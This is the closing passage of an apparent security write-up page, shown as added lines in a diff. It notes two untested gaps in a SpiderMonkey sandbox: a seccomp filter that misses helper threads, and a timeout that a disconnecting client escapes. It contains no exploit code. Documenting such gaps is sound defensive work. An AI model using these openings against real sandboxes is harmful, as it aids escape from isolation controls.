+            Two loose ends remain in the played version. <code>seccomp_load</code> applies the filter to the calling thread only, and the eight <code>JS Helper</code> threads that SpiderMonkey starts before <code>lock_down()</code> run under Docker's default profile alone — whether code can be run on one of them to open the roster directly was not tested. And the 20-second kill only applies while the connection stays open. A client that disconnects during <code>RUN</code> leaves the child running.
+          </div>
+        </section>
+
+      </article>
+
+      <footer class="site-footer">
+        <p>2026 &copy; Alexandru Hossu</p>
+      </footer>
+
+    </div>
+  </body>
+</html>
